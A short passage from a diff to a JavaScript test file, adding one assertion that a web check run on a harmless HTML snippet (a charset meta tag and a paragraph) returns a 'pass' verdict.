+  assert.equal((await runWeb(B3('<meta charset="utf-8"><p>x</p>'))).verdict, "pass");
 });
